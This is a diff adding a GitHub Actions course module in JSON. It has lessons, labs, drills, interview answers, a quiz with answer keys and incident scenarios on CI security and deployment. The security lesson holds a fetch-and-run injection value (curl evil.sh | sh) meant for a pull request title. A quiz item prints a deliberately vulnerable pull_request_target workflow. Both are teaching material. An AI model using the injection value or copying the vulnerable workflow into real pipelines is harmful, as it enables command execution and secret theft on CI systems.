@@ -1,0 +1,707 @@
+{
+  "id": "githubactions",
+  "order": 16,
+  "title": "GitHub Actions",
+  "tagline": "Pipelines next to your code",
+  "subjects": [
+    "GITHUB_ACTIONS"
+  ],
+  "lessons": [
+    {
+      "id": "start",
+      "level": "BASIC",
+      "module": "Foundations",
+      "minutes": 10,
+      "title": "Your first workflow",
+      "sections": [
+        {
+          "heading": "The words",
+          "body": "A workflow is a YAML file in .github/workflows. An event starts it. It has jobs, and each job runs on its own fresh machine, the runner. A job has steps: a shell command (run) or a ready action (uses).",
+          "code": "name: CI\non:\n  push:\n    branches: [main]\n  pull_request:\n\npermissions:\n  contents: read\n\njobs:\n  test:\n    runs-on: ubuntu-latest\n    timeout-minutes: 10\n    steps:\n      - uses: actions/checkout@v7\n      - uses: actions/setup-python@v7\n        with:\n          python-version: \"3.13\"\n          cache: pip\n      - run: pip install -r requirements.txt\n      - run: pytest -q"
+        },
+        {
+          "heading": "Compare with Jenkins",
+          "body": "Jenkinsfile = workflow file. Agent = runner. Stage = job. Plugin = action. Credentials = secrets. The big difference: GitHub runs the server, and each job starts with an empty machine, so nothing is left from the last build. Your repository uses both, so you can compare them."
+        },
+        {
+          "heading": "Why checkout?",
+          "body": "The runner is empty. Without actions/checkout your code is not there. It fetches only the last commit; use fetch-depth: 0 if you need the history."
+        },
+        {
+          "heading": "What does it cost?",
+          "body": "For public repositories, the standard runners are free. Private ones have a number of free minutes each month that depends on the plan. Windows and macOS cost more per minute than Linux."
+        },
+        {
+          "heading": "Read a failure",
+          "body": "Open the run, then the red job, then the red step. \"Re-run failed jobs\" repeats only those, and can turn on debug logging."
+        }
+      ],
+      "takeaways": [
+        "Workflow, job, step, and a fresh runner for each job",
+        "Checkout first",
+        "Always set permissions and timeout-minutes",
+        "Standard runners are free for public repositories"
+      ]
+    },
+    {
+      "id": "events",
+      "level": "BASIC",
+      "module": "Foundations",
+      "minutes": 9,
+      "title": "Events, conditions and order",
+      "sections": [
+        {
+          "heading": "Useful events",
+          "body": "push, pull_request, schedule (cron in UTC), workflow_dispatch (a button with inputs), release, and workflow_call (called by another workflow). paths limits it to changed folders.",
+          "code": "on:\n  workflow_dispatch:\n    inputs:\n      environment:\n        type: choice\n        options: [test, prod]\n  schedule:\n    - cron: \"17 4 * * 1\"     # Monday 04:17 UTC"
+        },
+        {
+          "heading": "Order",
+          "body": "Jobs run at the same time. needs makes one wait for another. If the first fails, the second is skipped."
+        },
+        {
+          "heading": "Conditions",
+          "body": "if decides for a job or a step.",
+          "code": "# for a job\ndeploy:\n  needs: test\n  if: github.ref == 'refs/heads/main'\n\n# for a step\n- name: Send a message when something failed\n  if: failure()\n  run: ./notify.sh"
+        },
+        {
+          "heading": "Only the newest",
+          "body": "If you push three times quickly, three runs start. concurrency cancels the old ones. For a deployment do not cancel, but let them wait.",
+          "code": "concurrency:\n  group: ${{ github.workflow }}-${{ github.ref }}\n  cancel-in-progress: true"
+        },
+        {
+          "heading": "A trap with required checks",
+          "body": "If a workflow is skipped because of paths, a required check stays \"waiting\" and nobody can merge. Put the decision inside the workflow with an if at the job instead: a skipped job counts as success."
+        }
+      ],
+      "takeaways": [
+        "needs gives the order",
+        "Cancel old test runs, never a running deployment",
+        "A skipped job passes, a skipped workflow blocks"
+      ]
+    },
+    {
+      "id": "data",
+      "level": "INTERMEDIATE",
+      "module": "Building",
+      "minutes": 10,
+      "title": "Variables, secrets, outputs, cache and artifacts",
+      "sections": [
+        {
+          "heading": "Three places for values",
+          "body": "env in the file for plain values. Variables (vars) in the settings for values that differ between environments. Secrets for everything confidential: GitHub hides them in the log, but only if they appear exactly as stored."
+        },
+        {
+          "heading": "From step to step",
+          "body": "Each step is a new shell, so export does not survive. Write to special files.",
+          "code": "- id: version\n  run: |\n    echo \"tag=$(git rev-parse --short HEAD)\" >> \"$GITHUB_OUTPUT\"\n    echo \"APP_ENV=test\" >> \"$GITHUB_ENV\"\n    echo \"### Built version\" >> \"$GITHUB_STEP_SUMMARY\"\n- run: echo \"${{ steps.version.outputs.tag }} $APP_ENV\""
+        },
+        {
+          "heading": "From job to job",
+          "body": "Jobs run on different machines. Small values: outputs of the job. Files: an artifact, with upload-artifact and download-artifact."
+        },
+        {
+          "heading": "Cache or artifact?",
+          "body": "A cache makes the next run faster, and it may be missing. An artifact is a result that you want to keep. Never deploy from a cache.",
+          "code": "- uses: actions/cache@v6\n  with:\n    path: ~/.gradle/caches\n    key: gradle-${{ runner.os }}-${{ hashFiles('**/*.gradle.kts') }}\n    restore-keys: gradle-${{ runner.os }}-"
+        },
+        {
+          "heading": "The key",
+          "body": "It contains a hash of the lock files. If they change, a new cache is made. A cache is never changed after it was written."
+        }
+      ],
+      "takeaways": [
+        "GITHUB_OUTPUT and GITHUB_ENV carry values between steps",
+        "Artifacts carry files between jobs",
+        "Cache is for speed, artifact is a result"
+      ]
+    },
+    {
+      "id": "matrix",
+      "level": "INTERMEDIATE",
+      "module": "Building",
+      "minutes": 9,
+      "title": "Matrix, services and reuse",
+      "sections": [
+        {
+          "heading": "Matrix",
+          "body": "One job for many versions. fail-fast: false shows all results, not only the first failure.",
+          "code": "strategy:\n  fail-fast: false\n  matrix:\n    python: [\"3.12\", \"3.13\", \"3.14\"]\n    os: [ubuntu-latest, windows-latest]\nruns-on: ${{ matrix.os }}"
+        },
+        {
+          "heading": "Service containers",
+          "body": "A real database for the test, next to the job.",
+          "code": "services:\n  db:\n    image: postgres:18\n    env:\n      POSTGRES_PASSWORD: test-only\n    ports: [\"5432:5432\"]\n    options: >-\n      --health-cmd pg_isready --health-interval 5s --health-retries 10"
+        },
+        {
+          "heading": "Reusable workflow",
+          "body": "A complete workflow that others call, with inputs and secrets. Good for \"all our services are deployed in the same way\".",
+          "code": "jobs:\n  deploy:\n    uses: my-org/pipelines/.github/workflows/deploy.yml@v3\n    with:\n      environment: prod\n    secrets: inherit"
+        },
+        {
+          "heading": "Composite action",
+          "body": "Some steps in one package that you use as a step. Choose it for \"set up our tools\". Choose a reusable workflow for whole jobs."
+        }
+      ],
+      "takeaways": [
+        "Matrix tests many versions at once",
+        "Test with a real database in a service container",
+        "Reusable workflow for jobs, composite action for steps"
+      ]
+    },
+    {
+      "id": "docker",
+      "level": "INTERMEDIATE",
+      "module": "Delivery",
+      "minutes": 11,
+      "title": "Build and publish an image",
+      "sections": [
+        {
+          "heading": "The complete job",
+          "body": "Buildx builds, the cache lives in GitHub, and the image goes to ghcr.io. GITHUB_TOKEN exists only during the job, so you need no password.",
+          "code": "image:\n  runs-on: ubuntu-latest\n  timeout-minutes: 20\n  permissions:\n    contents: read\n    packages: write\n  steps:\n    - uses: actions/checkout@v7\n    - uses: docker/setup-buildx-action@v4\n    - uses: docker/login-action@v4\n      with:\n        registry: ghcr.io\n        username: ${{ github.actor }}\n        password: ${{ secrets.GITHUB_TOKEN }}\n    - uses: docker/build-push-action@v7\n      with:\n        push: ${{ github.event_name != 'pull_request' }}\n        tags: ghcr.io/${{ github.repository }}:${{ github.sha }}\n        cache-from: type=gha\n        cache-to: type=gha,mode=max"
+        },
+        {
+          "heading": "Which tag?",
+          "body": "The commit hash: it is unique and leads you back to the code. Add a version such as 2.4.1 for people. Never deploy latest: nobody knows what it was yesterday."
+        },
+        {
+          "heading": "Build once",
+          "body": "The image that passed the tests is the image that goes to production. Do not build it again for each environment, or you test one thing and ship another."
+        },
+        {
+          "heading": "Pull requests from strangers",
+          "body": "They get a token that can only read, and no secrets. That is good. So build the image for them, but do not push it."
+        }
+      ],
+      "takeaways": [
+        "GITHUB_TOKEN with packages: write is enough for ghcr.io",
+        "Tag with the commit hash",
+        "Build once, deploy the same image everywhere"
+      ]
+    },
+    {
+      "id": "deploy",
+      "level": "ADVANCED",
+      "module": "Delivery",
+      "minutes": 12,
+      "title": "Deploy without stored keys",
+      "sections": [
+        {
+          "heading": "OIDC",
+          "body": "GitHub can prove to a cloud which repository and branch a job belongs to, with a signed token. The cloud gives back access for about an hour. No client secret, no access key, nothing to renew.",
+          "code": "permissions:\n  id-token: write\n  contents: read\nsteps:\n  - uses: azure/login@v3\n    with:\n      client-id: ${{ vars.AZURE_CLIENT_ID }}\n      tenant-id: ${{ vars.AZURE_TENANT_ID }}\n      subscription-id: ${{ vars.AZURE_SUBSCRIPTION_ID }}\n\n  # the same idea for AWS\n  - uses: aws-actions/configure-aws-credentials@v6\n    with:\n      role-to-assume: arn:aws:iam::111122223333:role/shop-deploy\n      aws-region: eu-central-1"
+        },
+        {
+          "heading": "The trust must be narrow",
+          "body": "On the cloud side you say exactly who may come. repo:my-org/shop:environment:prod is good. repo:my-org/* lets each repository of the company deploy to production."
+        },
+        {
+          "heading": "Environments",
+          "body": "An environment such as prod has its own secrets and rules: a person must approve, a waiting time, only certain branches. Which of these rules you get for private repositories depends on your plan.",
+          "code": "deploy:\n  needs: image\n  environment:\n    name: prod\n    url: https://shop.example.com\n  concurrency: deploy-prod"
+        },
+        {
+          "heading": "Push or pull",
+          "body": "The workflow can change the cluster itself (push). Or it only writes the new image tag to a Git repository, and Argo CD or Flux in the cluster fetches it (pull). With pull, GitHub needs no access to the cluster at all."
+        },
+        {
+          "heading": "After the deployment",
+          "body": "Call the health page, watch the error rate for some minutes, and know how you go back: deploy the last good tag again."
+        }
+      ],
+      "takeaways": [
+        "OIDC: id-token: write and no stored keys",
+        "Limit the trust to repository and environment",
+        "Environments add approval and their own secrets",
+        "GitOps: the cluster pulls, GitHub needs no access"
+      ]
+    },
+    {
+      "id": "security",
+      "level": "ADVANCED",
+      "module": "Security",
+      "minutes": 13,
+      "title": "Workflows are an attack target",
+      "sections": [
+        {
+          "heading": "Why attackers love them",
+          "body": "A workflow has secrets, rights to your code and a way into the cloud. In March 2026 attackers moved almost all version tags of a well-known security scanner action to their own code. Every pipeline that used a tag ran it, with its secrets."
+        },
+        {
+          "heading": "Pin to a commit",
+          "body": "A tag can be moved, a full commit hash cannot. Write the version as a comment, and let Dependabot propose updates.",
+          "code": "- uses: actions/checkout@<40 characters of the commit> # v7.0.1\n\n# find the hash of a tag:\ngit ls-remote https://github.com/actions/checkout v7.0.1"
+        },
+        {
+          "heading": "Script injection",
+          "body": "GitHub puts the expression into the script BEFORE the shell starts. A pull request with the title a\"; curl evil.sh | sh; # runs a command. Use an environment variable: then it is only text.",
+          "code": "# dangerous\n- run: echo \"${{ github.event.pull_request.title }}\"\n# safe\n- env:\n    TITLE: ${{ github.event.pull_request.title }}\n  run: echo \"$TITLE\""
+        },
+        {
+          "heading": "pull_request_target",
+          "body": "It runs with your secrets, also for pull requests from strangers. If it then checks out and runs their code, they have your secrets. Since version 7, actions/checkout refuses the common cases. Best: do not use this event with code from others at all."
+        },
+        {
+          "heading": "Small rights",
+          "body": "permissions: contents: read at the top, more only in the job that needs it. In the settings of the repository, the default for GITHUB_TOKEN should be \"read\"."
+        },
+        {
+          "heading": "Your own runners",
+          "body": "A self-hosted runner on a public repository is dangerous: a stranger can open a pull request and run code inside your network. Use them for private repositories, in throw-away machines, without more rights than needed."
+        },
+        {
+          "heading": "Tools that check",
+          "body": "actionlint finds mistakes, zizmor finds security problems in workflows. Both run in seconds."
+        }
+      ],
+      "takeaways": [
+        "Pin actions of others to a full commit hash",
+        "Never put ${{ user text }} into run",
+        "permissions as small as possible",
+        "No self-hosted runners on public repositories"
+      ]
+    },
+    {
+      "id": "speed",
+      "level": "ADVANCED",
+      "module": "Security",
+      "minutes": 9,
+      "title": "Fast, cheap and easy to repair",
+      "sections": [
+        {
+          "heading": "Find the slow part",
+          "body": "Open the run and look at the time of each step. Typical: installing packages (use the cache), building an image (order of the layers, build cache), tests (split them over a matrix)."
+        },
+        {
+          "heading": "Save minutes",
+          "body": "paths for documentation changes, concurrency for old runs, timeout-minutes for hanging jobs. The default limit is six hours, and a hanging private job uses your minutes all that time."
+        },
+        {
+          "heading": "Find errors without 20 commits",
+          "body": "Put the logic in a script in the repository, so that you can run it on your laptop. The workflow only calls it. actionlint finds typing mistakes before you push. act runs workflows locally in Docker, with some differences."
+        },
+        {
+          "heading": "Flaky tests",
+          "body": "A test that sometimes fails teaches people to press \"re-run\" without reading. Mark it, count it, repair it in a week or delete it."
+        },
+        {
+          "heading": "Runners that scale",
+          "body": "For own machines on Kubernetes, the Actions Runner Controller starts a pod for each job and removes it afterwards."
+        }
+      ],
+      "takeaways": [
+        "Measure the steps before you change something",
+        "Logic in scripts, not in YAML",
+        "Set timeout-minutes: the default is six hours"
+      ]
+    }
+  ],
+  "labs": [
+    {
+      "id": "repair-lab",
+      "level": "INTERMEDIATE",
+      "minutes": 40,
+      "title": "Repair an insecure workflow",
+      "goal": "Find mistakes and security holes in a workflow, without pushing anything.",
+      "needs": "Docker Desktop, and the practice environment in the folder lab of this project",
+      "cost": "Free",
+      "steps": [
+        {
+          "text": "Start the mission.",
+          "command": "bash lab/lab.sh start actions-workflow\nbash lab/lab.sh shell\ncd /work/actions-workflow"
+        },
+        {
+          "text": "Read the file and write down what looks wrong before you use a tool.",
+          "command": "cat .github/workflows/ci.yml"
+        },
+        {
+          "text": "Let the tool check it.",
+          "command": "actionlint",
+          "expect": "Unknown runner label, needs, and an injection warning"
+        },
+        {
+          "text": "Repair one problem after another and run actionlint again each time.",
+          "command": "nano .github/workflows/ci.yml",
+          "expect": "No output means no mistakes"
+        },
+        {
+          "text": "Add what no tool demands: permissions, time limits and the condition for main."
+        },
+        {
+          "text": "Check.",
+          "command": "exit\nbash lab/lab.sh check actions-workflow",
+          "expect": "Mission complete: 6 of 6."
+        }
+      ],
+      "challenge": "Look at the workflow of your own app in .github/workflows. Which three things would you improve?"
+    },
+    {
+      "id": "first-lab",
+      "level": "BASIC",
+      "minutes": 25,
+      "title": "A workflow with a summary",
+      "goal": "Write a small workflow in a repository of your own and read its result.",
+      "needs": "A GitHub account and a new, public practice repository",
+      "cost": "Free",
+      "steps": [
+        {
+          "text": "Create the file in a new branch.",
+          "command": "git switch -c ci\nmkdir -p .github/workflows\ncat > .github/workflows/hello.yml <<'EOF'\nname: Hello\non: [push, workflow_dispatch]\npermissions:\n  contents: read\njobs:\n  hello:\n    runs-on: ubuntu-latest\n    timeout-minutes: 5\n    steps:\n      - uses: actions/checkout@v7\n      - id: count\n        run: echo \"files=$(git ls-files | wc -l)\" >> \"$GITHUB_OUTPUT\"\n      - run: |\n          echo \"### Report\" >> \"$GITHUB_STEP_SUMMARY\"\n          echo \"This repository has ${{ steps.count.outputs.files }} files.\" >> \"$GITHUB_STEP_SUMMARY\"\nEOF"
+        },
+        {
+          "text": "Commit and push.",
+          "command": "git add .github\ngit commit -m \"ci: add first workflow\"\ngit push -u origin ci"
+        },
+        {
+          "text": "Open the tab Actions, then the run.",
+          "expect": "A green job, and your report below it"
+        },
+        {
+          "text": "Break it on purpose: change wc -l to wc -x, push, and find the error in the log.",
+          "expect": "wc: invalid option"
+        },
+        {
+          "text": "Repair it and start it by hand with \"Run workflow\". The button appears only when the file is on the main branch."
+        }
+      ],
+      "challenge": "Add a matrix with two operating systems. Why does one of them need shell: bash?"
+    },
+    {
+      "id": "image-ci-lab",
+      "level": "ADVANCED",
+      "minutes": 60,
+      "title": "Build, scan and publish an image",
+      "goal": "Create a pipeline that builds an image, scans it and publishes it only from main.",
+      "needs": "A public GitHub repository with a Dockerfile",
+      "cost": "Free for public repositories",
+      "steps": [
+        {
+          "text": "Write the job from the lesson \"Build and publish an image\"."
+        },
+        {
+          "text": "First build without pushing, with load: true, and scan the result with Trivy. Let the step fail for HIGH and CRITICAL with a fix.",
+          "command": "trivy image --severity HIGH,CRITICAL --ignore-unfixed --exit-code 1 shop:test",
+          "expect": "The job is red if a known hole can be closed"
+        },
+        {
+          "text": "Then push only on main.",
+          "expect": "The image appears under Packages"
+        },
+        {
+          "text": "Pin each action to its commit hash.",
+          "command": "git ls-remote https://github.com/docker/build-push-action v7.4.0",
+          "expect": "40 characters"
+        },
+        {
+          "text": "Open a pull request. The image must be built, but not published.",
+          "expect": "No new tag in the registry"
+        }
+      ],
+      "challenge": "Add actions/attest-build-provenance, and check the image with gh attestation verify."
+    }
+  ],
+  "drills": [
+    {
+      "id": "run-list",
+      "task": "Show the last workflow runs with the GitHub command line.",
+      "answers": [
+        "gh run list"
+      ],
+      "hint": "gh run",
+      "why": "Faster than the browser."
+    },
+    {
+      "id": "run-watch",
+      "task": "Follow the running workflow in the terminal.",
+      "answers": [
+        "gh run watch"
+      ],
+      "hint": "gh run",
+      "why": "It ends when the run ends, and --exit-status gives its result."
+    },
+    {
+      "id": "failed-log",
+      "task": "Show only the log of the failed steps of run 1234.",
+      "answers": [
+        "gh run view 1234 --log-failed"
+      ],
+      "hint": "gh run view with one option",
+      "why": "You do not need to search in a thousand lines."
+    },
+    {
+      "id": "dispatch",
+      "task": "Start the workflow deploy.yml by hand.",
+      "answers": [
+        "gh workflow run deploy.yml"
+      ],
+      "hint": "gh workflow run",
+      "why": "It needs the event workflow_dispatch."
+    },
+    {
+      "id": "rerun",
+      "task": "Repeat only the failed jobs of run 1234.",
+      "answers": [
+        "gh run rerun 1234 --failed",
+        "gh run rerun --failed 1234"
+      ],
+      "hint": "gh run rerun",
+      "why": "The successful jobs are not repeated."
+    },
+    {
+      "id": "sha",
+      "task": "Find the commit of the tag v7.0.1 of https://github.com/actions/checkout without cloning.",
+      "answers": [
+        "git ls-remote https://github.com/actions/checkout v7.0.1",
+        "git ls-remote https://github.com/actions/checkout.git v7.0.1",
+        "git ls-remote https://github.com/actions/checkout refs/tags/v7.0.1"
+      ],
+      "hint": "git ls-remote",
+      "why": "You need the hash to pin an action."
+    }
+  ],
+  "interview": [
+    {
+      "id": "jenkins-vs",
+      "level": "BASIC",
+      "question": "GitHub Actions or Jenkins?",
+      "answer": "Actions when the code is on GitHub: no server to care for, a fresh runner for each job, and OIDC to the cloud. Jenkins when a company needs full control, special hardware, or has hundreds of existing pipelines. I have built the same app with both, and the Jenkins one needs more care: updates, plugins, backups."
+    },
+    {
+      "id": "cache-artifact",
+      "level": "BASIC",
+      "question": "Cache or artifact?",
+      "answer": "A cache makes a later run faster and may disappear at any time, so the job must work without it. An artifact is an output I want to keep or give to another job. I never deploy something from a cache."
+    },
+    {
+      "id": "oidc",
+      "level": "INTERMEDIATE",
+      "question": "How does your workflow log in to the cloud?",
+      "answer": "With OIDC. The job asks GitHub for a signed token that says which repository, branch and environment it is. The cloud trusts exactly that combination and returns access for a short time. There is no secret to store, to leak or to renew."
+    },
+    {
+      "id": "injection",
+      "level": "INTERMEDIATE",
+      "question": "What is script injection in a workflow?",
+      "answer": "GitHub replaces ${{ }} before the shell starts. If I put a pull request title or a branch name into run, an attacker writes a command into it. I pass it through env and use the variable in quotes."
+    },
+    {
+      "id": "pin",
+      "level": "ADVANCED",
+      "question": "Why pin actions to a commit hash?",
+      "answer": "A tag can be moved to other code. This happened in 2025 with tj-actions and in 2026 with the Trivy action: thousands of pipelines ran foreign code with their secrets. A full hash always means the same code. Dependabot updates the hashes, and I read the change."
+    },
+    {
+      "id": "slow-ci",
+      "level": "ADVANCED",
+      "question": "The pipeline takes 35 minutes. What do you do?",
+      "answer": "I look at the time of each step first. Then caching of packages and image layers, running independent jobs at the same time, splitting tests over a matrix, and starting only what the change touches. My goal is ten minutes for a pull request, because people stop waiting after that. Slow tests can run at night."
+    },
+    {
+      "id": "monorepo",
+      "level": "ADVANCED",
+      "question": "How do you organise pipelines for 50 services?",
+      "answer": "One reusable workflow for build and deployment, in its own repository and with versions. Each service has a file of ten lines that calls it. A change to the standard is tested with one service first, and then the others move to the new version. Nobody copies 300 lines of YAML."
+    }
+  ],
+  "quiz": [
+    {
+      "id": "gha-env",
+      "subject": "GITHUB_ACTIONS",
+      "type": "CODE_BUG_HUNT",
+      "difficulty": "ASSOCIATE_REFRESH",
+      "pillar": "CICD_AUTOMATION",
+      "title": "The lost variable",
+      "scenario": "The second step prints an empty line. Why?",
+      "code": "- run: export VERSION=2.4.1\n- run: echo \"$VERSION\"",
+      "options": [
+        "Each step is a new shell. Write the value to GITHUB_ENV",
+        "VERSION is a reserved word",
+        "export works only on Windows",
+        "The steps run at the same time"
+      ],
+      "correct": 0,
+      "why": "export ends with the shell of its step.",
+      "checks": "Write: echo \"VERSION=2.4.1\" >> \"$GITHUB_ENV\"."
+    },
+    {
+      "id": "gha-perm",
+      "subject": "GITHUB_ACTIONS",
+      "type": "PRODUCTION_FIRE",
+      "difficulty": "SENIOR_ENGINEER",
+      "pillar": "CICD_AUTOMATION",
+      "title": "OIDC login fails",
+      "scenario": "azure/login says: Unable to get ACTIONS_ID_TOKEN_REQUEST_URL. What is missing?",
+      "options": [
+        "permissions: id-token: write",
+        "A client secret",
+        "A self-hosted runner",
+        "permissions: contents: write"
+      ],
+      "correct": 0,
+      "why": "Without this right the job cannot ask GitHub for its token.",
+      "checks": "When you write permissions, everything that you do not list becomes none. So add contents: read too."
+    },
+    {
+      "id": "gha-skip",
+      "subject": "GITHUB_ACTIONS",
+      "type": "PRODUCTION_FIRE",
+      "difficulty": "PRINCIPAL_ARCHITECT",
+      "pillar": "CICD_AUTOMATION",
+      "title": "The pull request waits for ever",
+      "scenario": "A pull request changes only README.md. The required check \"test\" stays on \"Expected\", and nobody can merge. The workflow has paths-ignore: \"**.md\". Why?",
+      "options": [
+        "The workflow never started, so the required check never reports",
+        "The runner is broken",
+        "Markdown needs a special test",
+        "The branch is too old"
+      ],
+      "correct": 0,
+      "why": "A skipped workflow reports nothing. A job that is skipped by if reports success.",
+      "checks": "Start the workflow always, and decide inside with a job condition."
+    },
+    {
+      "id": "gha-double",
+      "subject": "GITHUB_ACTIONS",
+      "type": "PRODUCTION_FIRE",
+      "difficulty": "SENIOR_ENGINEER",
+      "pillar": "CICD_AUTOMATION",
+      "title": "Two deployments at the same time",
+      "scenario": "Two merges within one minute start two deployments. The older one finishes last, and production has the old version. What helps?",
+      "options": [
+        "concurrency with a group for the deployment",
+        "A faster runner",
+        "continue-on-error: true",
+        "A matrix"
+      ],
+      "correct": 0,
+      "why": "With a concurrency group, only one deployment runs at a time and the next one waits.",
+      "checks": "Do not use cancel-in-progress for deployments: half a deployment is worse than a late one."
+    },
+    {
+      "id": "gitq_secret",
+      "subject": "GITHUB_ACTIONS",
+      "type": "PRODUCTION_FIRE",
+      "difficulty": "SENIOR_ENGINEER",
+      "pillar": "CICD_AUTOMATION",
+      "title": "A cloud key is in the public repository",
+      "scenario": "Someone committed an access key an hour ago. What comes first?",
+      "options": [
+        "Revoke the key at the provider",
+        "Delete the line and commit",
+        "Make the repository private",
+        "Rename the file"
+      ],
+      "correct": 0,
+      "why": "Assume that the key has been copied. Revoke it first, then clean up and investigate.",
+      "checks": "Getting the order right under pressure."
+    },
+    {
+      "id": "gha_target",
+      "subject": "GITHUB_ACTIONS",
+      "type": "CODE_BUG_HUNT",
+      "difficulty": "PRINCIPAL_ARCHITECT",
+      "pillar": "CICD_AUTOMATION",
+      "title": "A friendly workflow with a hole",
+      "scenario": "This workflow in a public repository tests pull requests from forks.",
+      "code": "on: pull_request_target\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n      - run: npm ci && npm test",
+      "options": [
+        "Code from strangers runs with access to secrets",
+        "The checkout is too old",
+        "npm test must run twice",
+        "It only works on Windows"
+      ],
+      "correct": 0,
+      "why": "pull_request_target gives secrets and a strong token, and the workflow then runs code from the fork. Use pull_request, which gives forks no secrets.",
+      "checks": "Knowing this famous attack."
+    },
+    {
+      "id": "gha_pin",
+      "subject": "GITHUB_ACTIONS",
+      "type": "INTERVIEW_TRAP",
+      "difficulty": "PRINCIPAL_ARCHITECT",
+      "pillar": "CICD_AUTOMATION",
+      "title": "Version tag or commit id?",
+      "scenario": "A security review asks why you use some-vendor/deploy@v3.",
+      "options": [
+        "The tag can be moved to other code; pin the full commit id",
+        "v3 is too old",
+        "Tags are slower than ids",
+        "Actions must be written in Bash"
+      ],
+      "correct": 0,
+      "why": "Whoever controls the action can move the tag, and the new code runs with your secrets. A commit id cannot change. Dependabot can keep it up to date.",
+      "checks": "Supply chain awareness."
+    }
+  ],
+  "scenarios": [
+    {
+      "id": "works-yesterday",
+      "level": "INTERMEDIATE",
+      "title": "Green yesterday, red today, and nobody changed the code",
+      "situation": "The main branch fails since this morning. The last commit is four days old and was green.",
+      "steps": [
+        {
+          "text": "Read the first error, not the last one.",
+          "command": "gh run view --log-failed | head -40",
+          "expect": "ERROR: No matching distribution found for cryptography==41.0.1"
+        },
+        {
+          "text": "Compare the good and the bad run: image of the runner, version of the tools.",
+          "expect": "Python 3.13 yesterday, 3.14 today"
+        },
+        {
+          "text": "Where does the version come from?",
+          "command": "grep -n \"python-version\" .github/workflows/*.yml",
+          "expect": "python-version: \"3.x\""
+        }
+      ],
+      "rootCause": "\"3.x\" means the newest version. It moved to a new release, and the old package has no build for it.",
+      "fix": "Set python-version to \"3.13\", and plan the upgrade as its own pull request.",
+      "prevention": "Fix the versions of the language, the packages and the actions. Let Dependabot propose updates, one at a time, with the tests.",
+      "interviewAnswer": "If the code did not change, the surroundings did. I compared both runs and found a new Python version, because the workflow asked for \"the newest\". I fixed the version, and since then updates come as pull requests that we can see."
+    },
+    {
+      "id": "bad-action",
+      "level": "ADVANCED",
+      "title": "A popular action was hacked",
+      "situation": "News in the morning: the tags of an action that you use in 14 repositories pointed to malicious code for 12 hours last night.",
+      "steps": [
+        {
+          "text": "Where do we use it, and how?",
+          "command": "gh search code --owner my-org \"vendor/scan-action\" --limit 100",
+          "expect": "11 repositories with a tag, 3 with a commit hash"
+        },
+        {
+          "text": "Which runs happened in the 12 hours?",
+          "command": "gh run list --repo my-org/shop --created \"2027-01-01T18:00..2027-01-02T06:00\"",
+          "expect": "9 runs in 4 repositories, all with a tag"
+        },
+        {
+          "text": "Which secrets could these jobs read?",
+          "expect": "A registry password, and a cloud key with rights to production"
+        },
+        {
+          "text": "Were the secrets used from somewhere else?",
+          "expect": "The cloud log shows one login from an unknown address"
+        }
+      ],
+      "rootCause": "The pipelines used a tag, and a tag can be moved. The job also had more secrets than the scan needed.",
+      "fix": "Stop the workflow, replace every secret that these jobs could read, starting with the cloud key, and check what the unknown login did. Then pin the action to a known good commit.",
+      "prevention": "Pin all actions, allow only a list of actions in the organization, use OIDC instead of keys, and give a scan job no secrets at all.",
+      "interviewAnswer": "I worked in this order: where do we use it, which runs happened in that time, and which secrets could they see. We replaced all of them, without waiting for proof that they were stolen. The three repositories with a pinned hash were safe, so now all are pinned."
+    }
+  ],
+  "resources": [
+    {
+      "title": "GitHub Actions: secure use reference",
+      "url": "https://docs.github.com/en/actions/reference/security/secure-use",
+      "note": "The official security rules."
+    },
+    {
+      "title": "GitHub Actions documentation",
+      "url": "https://docs.github.com/en/actions",
+      "note": "Syntax and examples."
+    }
+  ]
+}
